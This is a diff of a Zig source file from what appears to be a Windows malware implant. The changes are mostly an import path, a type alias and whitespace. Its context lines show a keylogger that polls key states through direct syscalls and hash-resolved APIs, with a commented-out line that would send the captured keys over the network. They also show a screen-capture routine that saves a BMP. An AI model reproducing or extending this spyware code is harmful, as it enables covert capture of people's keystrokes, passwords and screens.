@@ -1,6 +1,6 @@
 const std = @import("std");
 const common = @import("../common.zig");
-const resolver = @import("../api/resolver.zig");
+const resolver = @import("../resolver.zig");
 const syscalls = @import("syscalls.zig");
 const defs = @import("../definitions/definitions.zig");
 const dbg = common.dbg;
@@ -10,7 +10,7 @@ pub fn startKeylogger(allocator: std.mem.Allocator, duration_secs: u32) !void {
     defer buffer.deinit(allocator);
 
     const pGetTickCount64: defs.KERNEL32.G_TICK = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.H_GETTICKCOUNT64) orelse return error.MissingAPI);
-    
+
     const start_tick = pGetTickCount64();
     const duration_ms = @as(u64, duration_secs) * 1000;
 
@@ -21,7 +21,7 @@ pub fn startKeylogger(allocator: std.mem.Allocator, duration_secs: u32) !void {
         while (i < 256) : (i += 1) {
             const state = syscalls.NtUserGetAsyncKeyState(i);
             const is_pressed = (state & 0x8000) != 0;
-            
+
             if (is_pressed and last_state[@as(usize, @intCast(i))] == 0) {
                 // Key just pressed
                 try buffer.append(allocator, @as(u8, @intCast(i))); // Simplistic mapping for PoC
@@ -35,9 +35,9 @@ pub fn startKeylogger(allocator: std.mem.Allocator, duration_secs: u32) !void {
             // network.send(buffer.items);
             buffer.clearRetainingCapacity();
         }
-        
+
         // Sleep to prevent high CPU
-        const pSleep: *const fn (u32) callconv(common.WINAPI) void = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.H_SLEEP) orelse return error.MissingAPI);
+        const pSleep: defs.KERNEL32.SLEEP = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.H_SLEEP) orelse return error.MissingAPI);
         pSleep(10);
     }
 }
@@ -83,7 +83,7 @@ pub fn takeScreenshot() !void {
 
     const hbmScreen = pCreateCompatibleBitmap(hdcScreen, nWidth, nHeight) orelse return error.CaptureFailed;
     defer _ = pDeleteObject(hbmScreen);
-    
+
     _ = pSelectObject(hdcMemDC, hbmScreen);
     _ = pBitBlt(hdcMemDC, 0, 0, nWidth, nHeight, hdcScreen, 0, 0, defs.SRCCOPY);
 
@@ -100,7 +100,7 @@ pub fn takeScreenshot() !void {
     const scanline_bits = nWidth * 24 + 31;
     const aligned_scanline = @divTrunc(scanline_bits, 32) * 4;
     const dwBmpSize = @as(usize, @intCast(aligned_scanline)) * @as(usize, @intCast(nHeight));
-    
+
     const hHeap = pGetProcessHeap();
     const pPixels = pHeapAlloc(hHeap, 0, dwBmpSize) orelse return error.OutOfMemory;
     defer _ = pHeapFree(hHeap, 0, pPixels);
@@ -111,15 +111,15 @@ pub fn takeScreenshot() !void {
     var bfh_bytes: [14]u8 = undefined;
     bfh_bytes[0] = 'B';
     bfh_bytes[1] = 'M';
-    
+
     const file_size = 54 + @as(u32, @intCast(dwBmpSize));
     std.mem.writeInt(u32, bfh_bytes[2..6], file_size, .little);
-    
+
     bfh_bytes[6] = 0; // reserved1
     bfh_bytes[7] = 0;
     bfh_bytes[8] = 0; // reserved2
     bfh_bytes[9] = 0;
-    
+
     std.mem.writeInt(u32, bfh_bytes[10..14], 54, .little); // bfOffBits
 
     // 4. Save to File
